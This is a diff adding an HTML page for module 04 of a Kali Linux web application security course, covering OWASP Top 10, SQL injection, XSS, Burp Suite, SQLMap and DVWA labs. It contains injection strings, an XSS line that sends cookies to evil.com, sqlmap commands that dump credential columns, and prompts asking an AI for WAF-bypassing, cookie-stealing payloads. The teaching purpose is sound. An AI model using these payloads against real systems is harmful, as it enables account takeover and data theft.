@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="Module 04: Web Application Security — OWASP Top 10, Burp Suite, SQLMap, XSS, CSRF, DVWA">
+<meta name="color-scheme" content="dark light">
+<title>M04: Web App Security — CyberSkills Kali Linux</title>
+<meta property="og:type" content="website">
+<meta property="og:title" content="M04: Web App Security — OWASP Top 10, Burp Suite, SQLMap, XSS">
+<meta property="og:description" content="Module 04: OWASP Top 10 deep dive, Burp Suite mastery, SQLMap, XSS/CSRF, DVWA practice, OWASP ZAP, and AI payload generation.">
+<meta property="og:site_name" content="CyberSkills Kali Linux">
+<meta property="og:locale" content="en_US">
+<meta property="og:url" content="https://advent06564.github.io/cyber-chop/modules/04-web-app-security.html">
+<meta property="og:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:type" content="image/svg+xml">
+<meta name="twitter:image" content="https://advent06564.github.io/cyber-chop/images/og-banner.svg">
+<meta property="og:image:alt" content="CyberSkills Kali Linux — cybersecurity course banner with shield and lock icon on dark background">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="M04: Web App Security — OWASP Top 10 & Burp Suite">
+<meta name="twitter:description" content="SQL injection, XSS, CSRF, Burp Suite, SQLMap. Master web application penetration testing.">
+<meta name="robots" content="index, follow">
+<link rel="canonical" href="https://advent06564.github.io/cyber-chop/modules/04-web-app-security.html">
+<link rel="stylesheet" href="../css/style.css">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔐</text></svg>">
+</head>
+<body>
+<nav class="sidebar" aria-label="Course navigation">
+    <div class="sidebar-header"><a href="../index.html" class="logo"><span class="icon">🔐</span><span>CyberSkills</span></a><div class="subtitle">Kali Linux Edition</div></div>
+    <div class="sidebar-nav">
+        <div class="nav-section">Course Home</div><a href="../index.html">🏠 Course Overview</a>
+        <div class="nav-section">Core Modules</div>
+        <a href="01-foundations.html">01 Foundations & Setup</a><a href="02-reconnaissance.html">02 Reconnaissance</a><a href="03-vulnerability-analysis.html">03 Vulnerability Analysis</a>
+        <a href="04-web-app-security.html" class="active">04 Web App Security</a><a href="05-exploitation.html">05 Exploitation</a><a href="06-passwords-wireless.html">06 Password & Wireless</a><a href="07-defense-forensics.html">07 Defense & Forensics</a>
+        <div class="nav-section">Career</div><a href="08-soft-skills.html">08 Soft Skills & Career</a><a href="09-budget-paths.html">09 Learning Paths by Budget</a>
+        <div class="nav-section">Resources</div><a href="ai-prompt-library.html">🤖 AI Prompt Library</a>        <a href="ctf-challenges.html">🏴 CTF Challenge Arena</a>
+        <a href="progress.html">📊 Progress Dashboard</a>
+    </div>
+    <div class="sidebar-footer"><button id="theme-toggle" class="theme-toggle" aria-label="Toggle dark mode">🌙 Dark Mode</button></div>
+</nav>
+<div class="sidebar-overlay"></div><div class="main-content" role="main"><div class="top-bar"><button id="menu-toggle" class="menu-toggle" aria-label="Open menu">☰</button><strong>M04: Web App Security</strong></div>
+<div class="content-container">
+<div class="breadcrumbs"><a href="../index.html">Home</a> / <strong>Module 04</strong></div>
+<div class="module-header"><h1>Module 04: Web Application Security</h1><div class="module-meta"><span class="meta-tag meta-time">⏱️ 3-4 Weeks</span><span class="meta-tag meta-level">🎯 Intermediate</span><span class="meta-tag meta-category">📦 Web App Analysis</span></div></div>
+
+<h2>🧠 Part 1: Theory</h2>
+<p>Over 75% of all cyber attacks target web applications. Every company has a website, web portal, or API — and they're all potential entry points.</p>
+
+<h3>OWASP Top 10 (Still Current for 2026)</h3>
+<table>
+<thead><tr><th>#</th><th>Vulnerability</th><th>One-Line Description</th></tr></thead>
+<tbody>
+<tr><td><strong>A01</strong></td><td>Broken Access Control</td><td>Users access things they shouldn't (IDOR)</td></tr>
+<tr><td><strong>A02</strong></td><td>Cryptographic Failures</td><td>Sensitive data not properly encrypted</td></tr>
+<tr><td><strong>A03</strong></td><td>Injection</td><td>Untrusted data sent to interpreter (SQLi, CMDi)</td></tr>
+<tr><td><strong>A04</strong></td><td>Insecure Design</td><td>Flaws in application logic/architecture</td></tr>
+<tr><td><strong>A05</strong></td><td>Security Misconfiguration</td><td>Default settings, verbose errors</td></tr>
+<tr><td><strong>A06</strong></td><td>Vulnerable Components</td><td>Using outdated libraries</td></tr>
+<tr><td><strong>A07</strong></td><td>Auth Failures</td><td>Weak authentication mechanisms</td></tr>
+<tr><td><strong>A08</strong></td><td>Software & Data Integrity</td><td>Trusting unverified updates/data</td></tr>
+<tr><td><strong>A09</strong></td><td>Logging & Monitoring</td><td>Not detecting or responding to breaches</td></tr>
+<tr><td><strong>A10</strong></td><td>SSRF</td><td>Server fetches attacker-controlled URLs</td></tr>
+</tbody>
+</table>
+
+<h3>HTTP Fundamentals for Hackers</h3>
+<div class="pre-header">http</div>
+<pre><code>GET     /page.php?id=1          ← Request data (visible in URL)
+POST    /login.php              ← Send data (in request body)
+PUT     /api/user/1             ← Update/replace data
+DELETE  /api/user/1             ← Delete data
+OPTIONS /                       ← What methods are allowed?
+
+2xx Success   200 OK, 201 Created
+3xx Redirect  301 Moved, 302 Found
+4xx Client    400 Bad Request, 401 Unauthorized, 403 Forbidden, 404 Not Found
+5xx Server    500 Internal Error, 502 Bad Gateway
+
+# Security headers to check (missing = vulnerability):
+Strict-Transport-Security  Content-Security-Policy  X-Frame-Options</code></pre>
+
+<h3>Deep Dive: SQL Injection</h3>
+<div class="pre-header">sql</div>
+<pre><code>-- NORMAL QUERY:
+SELECT * FROM users WHERE username = '[INPUT]' AND password = '[INPUT]';
+
+-- ATTACKER INPUT for username: admin' --
+-- RESULTING QUERY:
+SELECT * FROM users WHERE username = 'admin' --' AND password = 'anything';
+-- Everything after -- is a COMMENT! → Logged in as admin!
+
+-- UNION-BASED SQLi: Steal data from other tables
+' UNION SELECT 1, username, password FROM users --</code></pre>
+
+<h4>SQL Injection Types</h4>
+<table>
+<thead><tr><th>Type</th><th>How It Works</th><th>Difficulty</th></tr></thead>
+<tbody>
+<tr><td><strong>In-Band (Classic)</strong></td><td>Results shown on the same page</td><td>⭐ Easy</td></tr>
+<tr><td><strong>Error-Based</strong></td><td>Extract data through error messages</td><td>⭐⭐ Medium</td></tr>
+<tr><td><strong>Blind Boolean</strong></td><td>Ask true/false, infer from behavior</td><td>⭐⭐⭐ Hard</td></tr>
+<tr><td><strong>Blind Time-Based</strong></td><td>Use delays to infer data</td><td>⭐⭐⭐ Hard</td></tr>
+</tbody>
+</table>
+
+<h3>XSS (Cross-Site Scripting)</h3>
+<div class="pre-header">html</div>
+<pre><code>&lt;!-- REFLECTED XSS: Injected in request, reflected in response --&gt;
+&lt;!-- URL: http://target.com/search?q=&lt;script&gt;alert(1)&lt;/script&gt; --&gt;
+
+&lt;!-- STORED XSS: Injected into database, shown to all visitors --&gt;
+&lt;!-- Comment: --&gt; &lt;script&gt;fetch('http://evil.com/?c='+document.cookie)&lt;/script&gt;
+
+&lt;!-- DOM-BASED XSS: Vulnerability in client-side JavaScript --&gt;</code></pre>
+
+<hr>
+<h2>🔨 Part 2: Practice</h2>
+
+<h3>Lab 4.1: Burp Suite Setup</h3>
+<div class="pre-header">bash</div>
+<pre><code># Start Burp Suite Community Edition
+burpsuite
+# 1. Set browser proxy to 127.0.0.1:8080
+# 2. Install Burp's CA certificate for HTTPS
+# 3. Proxy → Intercept is on → browse target
+# 4. Send to Repeater for manual testing</code></pre>
+
+<h4>Burp Suite Key Features</h4>
+<table>
+<thead><tr><th>Feature</th><th>What It Does</th><th>When To Use</th></tr></thead>
+<tbody>
+<tr><td><strong>Proxy</strong></td><td>Intercepts browser traffic</td><td>ALWAYS — core of Burp</td></tr>
+<tr><td><strong>Repeater</strong></td><td>Modify & resend requests</td><td>Manual parameter testing</td></tr>
+<tr><td><strong>Intruder</strong></td><td>Automated fuzzing</td><td>Brute-forcing, enumeration</td></tr>
+<tr><td><strong>Decoder</strong></td><td>Encode/decode data</td><td>URL, Base64, hex</td></tr>
+</tbody>
+</table>
+
+<h3>Lab 4.2: SQLMap</h3>
+<div class="pre-header">bash</div>
+<pre><code># Capture vulnerable request in Burp → Save to file
+sqlmap -r request.txt
+sqlmap -r request.txt --dbs
+sqlmap -r request.txt -D dbname --tables
+sqlmap -r request.txt -D dbname -T users -C username,password --dump</code></pre>
+
+<h3>Lab 4.3: DVWA Practice Target</h3>
+<div class="pre-header">bash</div>
+<pre><code>cd /var/www/html
+sudo git clone https://github.com/digininja/DVWA.git
+sudo chmod -R 777 DVWA
+# Access: http://localhost/DVWA
+# Default: admin / password
+# Set difficulty to "Low"</code></pre>
+
+<hr>
+<h2>🤖 Part 3: AI Tools, Prompts & Shortcuts</h2>
+<details><summary>Prompt: Burp Suite Request Analyzer</summary><div class="details-content"><p><em>Analyze this HTTP request for injection points, interesting headers, session weaknesses, and OWASP Top 10 categories. [PASTE BURP REQUEST]</em></p></div></details>
+<details><summary>Prompt: SQL Injection Coach</summary><div class="details-content"><p><em>I'm testing a parameter for SQL injection. Normal input "1" returns data. Input "1'" returns error: [PASTE ERROR]. Input "1'--" returns data. What type? Build exploitation path. What sqlmap flags?</em></p></div></details>
+<details><summary>Prompt: XSS Payload Generator</summary><div class="details-content"><p><em>Generate 10 XSS payloads using different tags, bypassing WAF filters, different execution methods. Include cookie-stealing and DOM-based variants.</em></p></div></details>
+
+<h3>Web Security AI Tools</h3>
+<table>
+<thead><tr><th>Tool</th><th>Use Case</th><th>Budget</th></tr></thead>
+<tbody>
+<tr><td><strong>Burp Suite Community</strong></td><td>Web proxy, repeater, decoder</td><td><span class="badge-free">Free</span></td></tr>
+<tr><td><strong>OWASP ZAP</strong></td><td>Automated web scanning, fuzzing</td><td><span class="badge-free">Free</span></td></tr>
+<tr><td><strong>PortSwigger Academy</strong></td><td>FREE web security training</td><td><span class="badge-free">Free</span></td></tr>
+</tbody>
+</table>
+
+<h2>📋 Module 04 Checklist</h2>
+<ul class="checklist">
+<li>Can set up and use Burp Suite (proxy, repeater, intruder)</li>
+<li>Understand all OWASP Top 10 at a practical level</li>
+<li>Can manually test for SQL injection</li>
+<li>Can run SQLMap effectively</li>
+<li>Can identify and test for XSS vulnerabilities</li>
+<li>Have set up and hacked DVWA on low/medium difficulty</li>
+<li>Generated and tested AI-suggested payloads</li>
+</ul>
+
+<div class="nav-buttons">
+<a href="03-vulnerability-analysis.html" class="nav-btn prev">Module 03: Vuln Analysis</a>
+<a href="05-exploitation.html" class="nav-btn next">Module 05: Exploitation</a>
+</div>
+</div></div>
+<button class="back-to-top" aria-label="Back to top">↑</button>
+<script src="../js/app.js"></script>
+<script src="../js/progress.js"></script>
+</body>
+</html>
